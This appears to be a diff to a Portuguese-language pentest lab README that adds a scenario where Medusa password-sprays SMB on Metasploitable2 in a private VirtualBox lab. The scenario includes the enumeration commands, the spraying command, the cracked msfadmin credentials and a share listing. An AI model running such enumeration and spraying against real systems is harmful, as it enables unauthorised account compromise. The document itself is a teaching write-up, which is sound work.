@@ -69,3 +69,44 @@ Testei manualmente na página Brute Force do DVWA, com admin / password, e apare
 O que isso prova
 O formulário do DVWA em Low não tem bloqueio por tentativas, nem CAPTCHA, nem token anti-CSRF. Com uma wordlist pequena, o Medusa testa as senhas uma a uma até acertar, e a senha password é uma das mais comuns — por isso estava na lista.
 Fix DVWA image reference in README
+Cenário 3 — Password spraying em SMB com Medusa
+Ambiente: Kali Linux 192.168.56.102 atacando o Metasploitable2
+192.168.56.101, em rede Host-Only 192.168.56.0/24, no VirtualBox.
+Teste feito somente neste laboratório próprio.
+Serviço alvo: SMB nas portas 139 e 445 — Samba 3.0.20-Debian.
+Enumeração de usuários
+nmap -p 139,445 -sV 192.168.56.101
+smbclient -L //192.168.56.101 -N
+enum4linux -a 192.168.56.101
+Usuários enumerados: msfadmin, user, service, postgres, root.
+Shares encontrados: print$, tmp, opt, IPC$, ADMIN$.
+Política de senhas: tamanho mínimo 0 e nenhum bloqueio por
+tentativas falhadas.
+Comando executado — password spraying
+Uma senha testada em muitos usuários, em vez de muitas
+senhas em um só usuário:
+medusa -h 192.168.56.101 -U /tmp/usuarios.txt -p msfadmin -M smbnt -t 4 -v 6
+-U /tmp/usuarios.txt: lista de usuários do enum4linux
+-p msfadmin: uma só senha para todos
+-M smbnt: módulo SMB, porta 445
+-t 4: 4 tentativas em paralelo
+Sem -f: no spraying, o objetivo é achar todas as contas
+  com aquela senha, não só a primeira.
+Resultado
+[2026-12-07 18:09:42 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]]
+Validação do acesso
+smbclient //192.168.56.101/tmp -U msfadmin%msfadmin
+smb: \> ls
+[. D 0 Mon Dec 7 18:10:19 2026
+.. D 0 Sun May 20 16:36:12 2012
+.ICE-unix DH 0 Mon Dec 7 17:08:52 2026
+.X11-unix DH 0 Mon Dec 7 17:09:01 2026
+4558_jsvc_up R 0 Mon Dec 7 17:09:24 2026
+.X0-lock HR 11 Mon Dec 7 17:09:01 2026]
+![Resultado do Medusa no SMB](images/images/dvwa-medusa-result.png)
+O que isso prova
+A enumeração anônima do SMB entregou a lista de usuários
+antes de qualquer senha, e o spraying encontrou contas
+com senhas fracas e iguais ao nome do usuário. Com a
+política sem lockout, um atacante pode testar senhas
+em várias contas sem travar nenhuma.
